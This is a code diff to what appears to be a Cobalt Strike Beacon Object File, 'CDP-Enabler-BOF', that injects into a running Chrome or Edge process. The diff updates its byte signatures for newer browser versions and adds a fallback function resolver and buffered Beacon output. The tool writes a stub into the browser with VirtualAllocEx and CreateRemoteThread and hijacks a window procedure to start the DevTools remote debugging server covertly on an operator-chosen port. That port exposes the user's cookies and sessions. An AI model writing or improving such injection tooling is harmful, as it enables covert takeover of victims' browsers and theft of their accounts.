@@ -15,6 +15,7 @@
 #include <windows.h>
 #include <tlhelp32.h>
 #include <stdint.h>
+#include <stdarg.h>
 
 #include "beacon.h"
 
@@ -57,6 +58,7 @@ WINUSERAPI BOOL    WINAPI USER32$IsWindowVisible(HWND);
 WINUSERAPI LRESULT WINAPI USER32$SendMessageA(HWND, UINT, WPARAM, LPARAM);
 
 WINBASEAPI int     __cdecl MSVCRT$_wcsicmp(const wchar_t*, const wchar_t*);
+WINBASEAPI int     __cdecl MSVCRT$vsnprintf(char*, size_t, const char*, va_list);
 
 #define CreateToolhelp32Snapshot KERNEL32$CreateToolhelp32Snapshot
 #define Process32FirstW          KERNEL32$Process32FirstW
@@ -89,6 +91,65 @@ WINBASEAPI int     __cdecl MSVCRT$_wcsicmp(const wchar_t*, const wchar_t*);
 #define lstrcmpiW                MSVCRT$_wcsicmp
 
 #define WM_START_CDP_REMOTE (WM_USER + 0x2451)
+#define INTERNAL_PRINTF_BUFSIZE 8192
+
+static char* internal_output __attribute__((section(".data"))) = NULL;
+static DWORD internal_output_size __attribute__((section(".data"))) = 0;
+
+static BOOL bofstart(void) {
+    internal_output = (char*)HeapAlloc(GetProcessHeap(), HEAP_ZERO_MEMORY,
+                                       INTERNAL_PRINTF_BUFSIZE);
+    internal_output_size = 0;
+    return internal_output != NULL;
+}
+
+static void printoutput(BOOL done) {
+    DWORD i;
+    if (internal_output && internal_output_size) {
+        BeaconOutput(CALLBACK_OUTPUT_UTF8, internal_output, (int)internal_output_size);
+        internal_output_size = 0;
+        for (i = 0; i < INTERNAL_PRINTF_BUFSIZE; i++) internal_output[i] = 0;
+    }
+    if (done && internal_output) {
+        HeapFree(GetProcessHeap(), 0, internal_output);
+        internal_output = NULL;
+    }
+}
+
+static void internal_printf(const char* format, ...) {
+    va_list args;
+    int needed;
+    char* formatted;
+    SIZE_T offset = 0;
+    SIZE_T i;
+
+    if (!internal_output || !format) return;
+    va_start(args, format);
+    needed = MSVCRT$vsnprintf(NULL, 0, format, args);
+    va_end(args);
+    if (needed <= 0) return;
+
+    formatted = (char*)HeapAlloc(GetProcessHeap(), 0, (SIZE_T)needed + 1);
+    if (!formatted) return;
+    va_start(args, format);
+    MSVCRT$vsnprintf(formatted, (SIZE_T)needed + 1, format, args);
+    va_end(args);
+
+    while (offset < (SIZE_T)needed) {
+        SIZE_T available = INTERNAL_PRINTF_BUFSIZE - internal_output_size;
+        SIZE_T remaining = (SIZE_T)needed - offset;
+        SIZE_T transfer = remaining < available ? remaining : available;
+        for (i = 0; i < transfer; i++)
+            internal_output[internal_output_size + i] = formatted[offset + i];
+        internal_output_size += (DWORD)transfer;
+        offset += transfer;
+        if (internal_output_size == INTERNAL_PRINTF_BUFSIZE) printoutput(FALSE);
+    }
+    HeapFree(GetProcessHeap(), 0, formatted);
+}
+
+#define BeaconPrintf(type, format, ...) internal_printf(format "\n", ##__VA_ARGS__)
+#define BOF_RETURN() do { printoutput(TRUE); return; } while (0)
 
 typedef struct {
     UINT64 hwnd;
@@ -117,6 +178,9 @@ typedef struct {
     const uint8_t* entry1_sig;
     const uint8_t* entry1_mask;
     size_t entry1_sig_len;
+    const uint8_t* entry1_alt_sig;
+    const uint8_t* entry1_alt_mask;
+    size_t entry1_alt_sig_len;
 } TARGET_CFG;
 
 static const unsigned char INSTALL_STUB[] = {
@@ -225,11 +289,11 @@ static const uint8_t CHROME_START_MASK[] = {
     1,1,1,1,1
 };
 
-/* Short unique operator new signature. */
-static const uint8_t OPERATOR_NEW_SIG[] = {
+/* Edge/Chrome 147 operator new signature. */
+static const uint8_t OPERATOR_NEW_SIG_V147[] = {
     0x40, 0x53, 0x48, 0x83, 0xEC, 0x20, 0x48, 0x8B, 0xD9, 0xEB
 };
-static const uint8_t OPERATOR_NEW_MASK[] = {
+static const uint8_t OPERATOR_NEW_MASK_V147[] = {
     1,1,1,1,1,1,1,1,1,1
 };
 
@@ -273,17 +337,55 @@ static const uint8_t CHROME_154_OPERATOR_NEW_MASK[] = {
     1,1,1
 };
 
-static const uint8_t VTABLE_ENTRY0_SIG[] = {
+/* Edge/Chrome 158 operator new signature. Relative call targets are masked. */
+static const uint8_t OPERATOR_NEW_SIG_V158[] = {
+    0x40, 0x53, 0x48, 0x83, 0xEC, 0x20, 0x48, 0x8B, 0xD9, 0xE8,
+    0x00, 0x00, 0x00, 0x00,
+    0x48, 0x85, 0xC0, 0x75, 0x19, 0x48, 0x8B, 0xCB, 0xE8,
+    0x00, 0x00, 0x00, 0x00,
+    0x85, 0xC0, 0x74, 0x13, 0x48, 0x8B, 0xCB, 0xE8,
+    0x00, 0x00, 0x00, 0x00,
+    0x48, 0x85, 0xC0, 0x74, 0xE7, 0x48, 0x83, 0xC4, 0x20, 0x5B, 0xC3
+};
+static const uint8_t OPERATOR_NEW_MASK_V158[] = {
+    1,1,1,1,1,1,1,1,1,1,
+    0,0,0,0,
+    1,1,1,1,1,1,1,1,1,
+    0,0,0,0,
+    1,1,1,1,1,1,1,1,
+    0,0,0,0,
+    1,1,1,1,1,1,1,1,1,1,1,1
+};
+
+static const uint8_t VTABLE_ENTRY0_SIG_V147[] = {
     0x56, 0x48, 0x83, 0xEC, 0x20, 0x48, 0x89, 0xCE,
     0xF6, 0xC2, 0x01, 0x74, 0x08, 0x48, 0x89, 0xF1,
     0xE8, 0x00, 0x00, 0x00, 0x00, 0x48, 0x89, 0xF0,
     0x48, 0x83, 0xC4, 0x20, 0x5E, 0xC3
 };
-static const uint8_t VTABLE_ENTRY0_MASK[] = {
+static const uint8_t VTABLE_ENTRY0_MASK_V147[] = {
     1,1,1,1,1,1,1,1,
     1,1,1,1,1,1,1,1,
     1,0,0,0,0,1,1,1,
     1,1,1,1,1,1
+};
+
+/* Edge/Chrome 158 TCPServerSocketFactory deleting destructor. */
+static const uint8_t VTABLE_ENTRY0_SIG_V158[] = {
+    0x56, 0x48, 0x83, 0xEC, 0x20, 0x48, 0x89, 0xCE,
+    0xF6, 0xC2, 0x01, 0x74, 0x0D,
+    0xBA, 0x10, 0x00, 0x00, 0x00,
+    0x48, 0x89, 0xF1, 0xE8,
+    0x00, 0x00, 0x00, 0x00,
+    0x48, 0x89, 0xF0, 0x48, 0x83, 0xC4, 0x20, 0x5E, 0xC3
+};
+static const uint8_t VTABLE_ENTRY0_MASK_V158[] = {
+    1,1,1,1,1,1,1,1,
+    1,1,1,1,1,
+    1,1,1,1,1,
+    1,1,1,1,
+    0,0,0,0,
+    1,1,1,1,1,1,1,1,1
 };
 
 /* Edge and Chrome each get their known-unique CreateForHttpServer signature. */
@@ -511,6 +613,65 @@ static int CountRemoteSignatureHits(HANDLE hProcess, uint8_t* start, SIZE_T size
     return count;
 }
 
+static void* ResolveUniqueRemoteSignature(HANDLE hProcess, uint8_t* start, SIZE_T size,
+                                          const uint8_t* primary_sig,
+                                          const uint8_t* primary_mask,
+                                          SIZE_T primary_len,
+                                          const uint8_t* fallback_sig,
+                                          const uint8_t* fallback_mask,
+                                          SIZE_T fallback_len) {
+    uintptr_t candidate = 0;
+    int hits = CountRemoteSignatureHits(hProcess, start, size, primary_sig,
+                                        primary_mask, primary_len, &candidate);
+    if (hits == 1 && candidate) return (void*)candidate;
+
+    if (fallback_sig && fallback_len) {
+        candidate = 0;
+        hits = CountRemoteSignatureHits(hProcess, start, size, fallback_sig,
+                                        fallback_mask, fallback_len, &candidate);
+        if (hits == 1 && candidate) return (void*)candidate;
+    }
+    return NULL;
+}
+
+static void* ResolveCallAfterMovEcxImmediate(HANDLE hProcess, uintptr_t function_start,
+                                             uint32_t immediate, uint8_t* text_base,
+                                             SIZE_T text_size) {
+    uint8_t code[0x200];
+    SIZE_T read = 0;
+    uintptr_t candidate = 0;
+    int hits = 0;
+    SIZE_T i;
+
+    if (!ReadProcessMemory(hProcess, (LPCVOID)function_start, code, sizeof(code), &read) ||
+        read < 10) {
+        BeaconPrintf(CALLBACK_ERROR,
+                     "[-] allocator call scan could not read start routine: %lu",
+                     (unsigned long)GetLastError());
+        return NULL;
+    }
+
+    for (i = 0; i + 10 <= read; i++) {
+        uint32_t value;
+        int32_t displacement;
+        uintptr_t target;
+        if (code[i] != 0xB9 || code[i + 5] != 0xE8) continue;
+        memcpy(&value, code + i + 1, sizeof(value));
+        if (value != immediate) continue;
+        memcpy(&displacement, code + i + 6, sizeof(displacement));
+        target = function_start + i + 10 + displacement;
+        BeaconPrintf(CALLBACK_OUTPUT,
+                     "[*] allocator call candidate +0x%lX -> 0x%p",
+                     (unsigned long)i, (void*)target);
+        if (target < (uintptr_t)text_base ||
+            target >= (uintptr_t)(text_base + text_size)) continue;
+        candidate = target;
+        hits++;
+    }
+    BeaconPrintf(CALLBACK_OUTPUT, "[*] valid allocator call candidates: %d", hits);
+    return hits == 1 ? (void*)candidate : NULL;
+}
+
 static int ScanRemoteForAllSignatures(HANDLE hProcess, uint8_t* start, SIZE_T size,
                                       const uint8_t* sig, const uint8_t* mask, SIZE_T sig_len,
                                       uint64_t* out_matches, int max_matches) {
@@ -615,7 +776,6 @@ static BOOL ResolveSymbolsRuntime(HANDLE hProcess, uintptr_t module_base, const 
     int destr_count = 0;
     int start_hits = 0;
     int new_hits = 0;
-    int entry1_hits = 0;
 
     if (!GetRemoteSectionInfo(hProcess, (uint8_t*)module_base, &text_base, &text_size, &rdata_base, &rdata_size)) {
         BeaconPrintf(CALLBACK_ERROR, "[-] Failed to read remote PE sections");
@@ -633,50 +793,53 @@ static BOOL ResolveSymbolsRuntime(HANDLE hProcess, uintptr_t module_base, const 
         return FALSE;
     }
 
-    if (target->browser_name[0] == 'e') {
-        new_hits = CountRemoteSignatureHits(
-            hProcess, text_base, text_size,
-            EDGE_154_OPERATOR_NEW_SIG, EDGE_154_OPERATOR_NEW_MASK,
-            sizeof(EDGE_154_OPERATOR_NEW_SIG), chrome_new);
-        if (new_hits == 0) {
+    BeaconPrintf(CALLBACK_OUTPUT, "[*] resolved start routine = 0x%p", (void*)*start_server);
+
+    *chrome_new = (uintptr_t)ResolveCallAfterMovEcxImmediate(
+        hProcess, *start_server, 0x90, text_base, text_size);
+    if (!*chrome_new) {
+        if (target->browser_name[0] == 'e') {
             new_hits = CountRemoteSignatureHits(
                 hProcess, text_base, text_size,
-                OPERATOR_NEW_SIG, OPERATOR_NEW_MASK,
-                sizeof(OPERATOR_NEW_SIG), chrome_new);
-        }
-    } else {
-        new_hits = CountRemoteSignatureHits(
-            hProcess, text_base, text_size,
-            CHROME_154_OPERATOR_NEW_SIG, CHROME_154_OPERATOR_NEW_MASK,
-            sizeof(CHROME_154_OPERATOR_NEW_SIG), chrome_new);
-        if (new_hits == 0) {
+                EDGE_154_OPERATOR_NEW_SIG, EDGE_154_OPERATOR_NEW_MASK,
+                sizeof(EDGE_154_OPERATOR_NEW_SIG), chrome_new);
+        } else {
             new_hits = CountRemoteSignatureHits(
                 hProcess, text_base, text_size,
-                OPERATOR_NEW_SIG, OPERATOR_NEW_MASK,
-                sizeof(OPERATOR_NEW_SIG), chrome_new);
+                CHROME_154_OPERATOR_NEW_SIG, CHROME_154_OPERATOR_NEW_MASK,
+                sizeof(CHROME_154_OPERATOR_NEW_SIG), chrome_new);
         }
+        if (new_hits != 1) *chrome_new = 0;
     }
-    if (new_hits != 1) {
-        BeaconPrintf(CALLBACK_ERROR, "[-] operator new signature must be unique (hits=%d)", new_hits);
+    if (!*chrome_new) {
+        *chrome_new = (uintptr_t)ResolveUniqueRemoteSignature(
+            hProcess, text_base, text_size,
+            OPERATOR_NEW_SIG_V147, OPERATOR_NEW_MASK_V147, sizeof(OPERATOR_NEW_SIG_V147),
+            OPERATOR_NEW_SIG_V158, OPERATOR_NEW_MASK_V158, sizeof(OPERATOR_NEW_SIG_V158));
+    }
+    if (!*chrome_new) {
+        BeaconPrintf(CALLBACK_ERROR, "[-] operator new signature not found");
         return FALSE;
     }
 
-    entry1_hits = CountRemoteSignatureHits(
-        hProcess, text_base, text_size, target->entry1_sig, target->entry1_mask,
-        target->entry1_sig_len, &entry1);
-    if (entry1_hits != 1) {
-        BeaconPrintf(CALLBACK_ERROR,
-                     "[-] CreateForHttpServer signature must be unique (hits=%d)",
-                     entry1_hits);
+    entry1 = (uintptr_t)ResolveUniqueRemoteSignature(
+        hProcess, text_base, text_size,
+        target->entry1_sig, target->entry1_mask, target->entry1_sig_len,
+        target->entry1_alt_sig, target->entry1_alt_mask, target->entry1_alt_sig_len);
+    if (!entry1) {
+        BeaconPrintf(CALLBACK_ERROR, "[-] CreateForHttpServer signature not found");
         return FALSE;
     }
 
     destr_count = ScanRemoteForAllSignatures(
-        hProcess, text_base, text_size, VTABLE_ENTRY0_SIG, VTABLE_ENTRY0_MASK, sizeof(VTABLE_ENTRY0_SIG),
+        hProcess, text_base, text_size,
+        VTABLE_ENTRY0_SIG_V147, VTABLE_ENTRY0_MASK_V147, sizeof(VTABLE_ENTRY0_SIG_V147),
         destr_addrs, 32);
-    if (destr_count > 32) {
-        BeaconPrintf(CALLBACK_ERROR, "[-] vtable entry-0 signature was too broad (hits>%d)", 32);
-        return FALSE;
+    if (destr_count < 32) {
+        destr_count += ScanRemoteForAllSignatures(
+            hProcess, text_base, text_size,
+            VTABLE_ENTRY0_SIG_V158, VTABLE_ENTRY0_MASK_V158, sizeof(VTABLE_ENTRY0_SIG_V158),
+            destr_addrs + destr_count, 32 - destr_count);
     }
 
     *factory_vtable = (uintptr_t)FindVtableInRdata(
@@ -692,8 +855,14 @@ static BOOL ResolveSymbolsRuntime(HANDLE hProcess, uintptr_t module_base, const 
 
 void go(char* args, int len) {
     TARGET_CFG targets[] = {
-        { "edge", L"msedge.exe", L"msedge.dll", EDGE_START_SIG, EDGE_START_MASK, sizeof(EDGE_START_SIG), EDGE_ENTRY1_SIG, NULL, sizeof(EDGE_ENTRY1_SIG) },
-        { "chrome", L"chrome.exe", L"chrome.dll", CHROME_START_SIG, CHROME_START_MASK, sizeof(CHROME_START_SIG), CHROME_ENTRY1_SIG, CHROME_ENTRY1_MASK, sizeof(CHROME_ENTRY1_SIG) }
+        { "edge", L"msedge.exe", L"msedge.dll",
+          EDGE_START_SIG, EDGE_START_MASK, sizeof(EDGE_START_SIG),
+          EDGE_ENTRY1_SIG, NULL, sizeof(EDGE_ENTRY1_SIG),
+          NULL, NULL, 0 },
+        { "chrome", L"chrome.exe", L"chrome.dll",
+          CHROME_START_SIG, CHROME_START_MASK, sizeof(CHROME_START_SIG),
+          CHROME_ENTRY1_SIG, CHROME_ENTRY1_MASK, sizeof(CHROME_ENTRY1_SIG),
+          EDGE_ENTRY1_SIG, NULL, sizeof(EDGE_ENTRY1_SIG) }
     };
     datap parser;
     TARGET_CFG* target = NULL;
@@ -718,28 +887,34 @@ void go(char* args, int len) {
     char* browser_arg = NULL;
     int browser_len = 0;
 
+    if (!bofstart()) {
+        static const char message[] = "[-] Failed to initialize the output buffer\n";
+        BeaconOutput(CALLBACK_ERROR, (char*)message, sizeof(message) - 1);
+        BOF_RETURN();
+    }
+
     BeaconPrintf(CALLBACK_OUTPUT, "=== CDP-Enabler-BOF ===");
 
     if (len <= 0) {
         BeaconPrintf(CALLBACK_ERROR, "[-] Missing required arguments. Expected: <chrome|edge> <port>");
-        return;
+        BOF_RETURN();
     }
 
     BeaconDataParse(&parser, args, len);
     browser_arg = BeaconDataExtract(&parser, &browser_len);
     if (!browser_arg || browser_len <= 0) {
         BeaconPrintf(CALLBACK_ERROR, "[-] Missing required browser argument. Expected: <chrome|edge>");
-        return;
+        BOF_RETURN();
     }
 
     if (BeaconDataLength(&parser) < 4) {
         BeaconPrintf(CALLBACK_ERROR, "[-] Missing required port argument.");
-        return;
+        BOF_RETURN();
     }
     port = BeaconDataInt(&parser);
     if (port <= 8999 || port > 65535) {
         BeaconPrintf(CALLBACK_ERROR, "[-] Invalid port: %d", port);
-        return;
+        BOF_RETURN();
     }
 
     for (ti = 0; ti < (int)(sizeof(targets)/sizeof(targets[0])); ti++) {
@@ -750,32 +925,32 @@ void go(char* args, int len) {
     }
     if (!target) {
         BeaconPrintf(CALLBACK_ERROR, "[-] Invalid browser argument. Expected 'chrome' or 'edge'.");
-        return;
+        BOF_RETURN();
     }
 
     pid = FindBrowserProcess(target->process_name);
     if (!pid) {
         BeaconPrintf(CALLBACK_ERROR, "[-] %ls browser process was not found", target->process_name);
-        return;
+        BOF_RETURN();
     }
     BeaconPrintf(CALLBACK_OUTPUT, "[+] Target = %ls, PID %lu", target->process_name, (unsigned long)pid);
 
     hwnd = FindBrowserWindowForPid(pid);
     if (!hwnd) {
         BeaconPrintf(CALLBACK_ERROR, "[-] Could not find top-level browser window");
-        return;
+        BOF_RETURN();
     }
     BeaconPrintf(CALLBACK_OUTPUT, "[+] Browser window 0x%p", hwnd);
 
     if (!GetRemoteModule(pid, target->module_name_w, &browser_base, &browser_size)) {
         BeaconPrintf(CALLBACK_ERROR, "[-] Could not locate target DLL in browser");
-        return;
+        BOF_RETURN();
     }
     BeaconPrintf(CALLBACK_OUTPUT, "[+] %ls base = 0x%p", target->module_name_w, (void*)browser_base);
 
     if (!GetRemoteSystemProc(pid, L"user32.dll", "SetWindowLongPtrA", &set_window_long_ptr_a)) {
         BeaconPrintf(CALLBACK_ERROR, "[-] Could not resolve remote SetWindowLongPtrA");
-        return;
+        BOF_RETURN();
     }
 
     hProcess = OpenProcess(PROCESS_CREATE_THREAD | PROCESS_QUERY_INFORMATION |
@@ -783,12 +958,12 @@ void go(char* args, int len) {
                            FALSE, pid);
     if (!hProcess) {
         BeaconPrintf(CALLBACK_ERROR, "[-] OpenProcess failed: %lu", (unsigned long)GetLastError());
-        return;
+        BOF_RETURN();
     }
 
     if (!ResolveSymbolsRuntime(hProcess, browser_base, target, &start_server, &chrome_new, &factory_vtable)) {
         CloseHandle(hProcess);
-        return;
+        BOF_RETURN();
     }
     BeaconPrintf(CALLBACK_OUTPUT, "[+] StartRemoteDebuggingServer = 0x%p", (void*)start_server);
     BeaconPrintf(CALLBACK_OUTPUT, "[+] operator new = 0x%p", (void*)chrome_new);
@@ -798,7 +973,7 @@ void go(char* args, int len) {
     if (!remote_mem) {
         BeaconPrintf(CALLBACK_ERROR, "[-] VirtualAllocEx failed: %lu", (unsigned long)GetLastError());
         CloseHandle(hProcess);
-        return;
+        BOF_RETURN();
     }
 
     local_page = (unsigned char*)HeapAlloc(GetProcessHeap(), 0, total_size);
@@ -806,7 +981,7 @@ void go(char* args, int len) {
         BeaconPrintf(CALLBACK_ERROR, "[-] HeapAlloc failed");
         VirtualFreeEx(hProcess, remote_mem, 0, MEM_RELEASE);
         CloseHandle(hProcess);
-        return;
+        BOF_RETURN();
     }
 
     bof_memset(&install_ctx, 0, sizeof(install_ctx));
@@ -841,7 +1016,7 @@ void go(char* args, int len) {
         HeapFree(GetProcessHeap(), 0, local_page);
         VirtualFreeEx(hProcess, remote_mem, 0, MEM_RELEASE);
         CloseHandle(hProcess);
-        return;
+        BOF_RETURN();
     }
 
     hThread = CreateRemoteThread(hProcess, NULL, 0,
@@ -852,7 +1027,7 @@ void go(char* args, int len) {
         HeapFree(GetProcessHeap(), 0, local_page);
         VirtualFreeEx(hProcess, remote_mem, 0, MEM_RELEASE);
         CloseHandle(hProcess);
-        return;
+        BOF_RETURN();
     }
     WaitForSingleObject(hThread, 5000);
     GetExitCodeThread(hThread, &exit_code);
@@ -866,7 +1041,7 @@ void go(char* args, int len) {
         HeapFree(GetProcessHeap(), 0, local_page);
         VirtualFreeEx(hProcess, remote_mem, 0, MEM_RELEASE);
         CloseHandle(hProcess);
-        return;
+        BOF_RETURN();
     }
     BeaconPrintf(CALLBACK_OUTPUT, "[+] Original WndProc = 0x%p", (void*)(uintptr_t)install_ctx.old_wndproc);
 
@@ -887,4 +1062,5 @@ void go(char* args, int len) {
     HeapFree(GetProcessHeap(), 0, local_page);
     VirtualFreeEx(hProcess, remote_mem, 0, MEM_RELEASE);
     CloseHandle(hProcess);
+    printoutput(TRUE);
 }
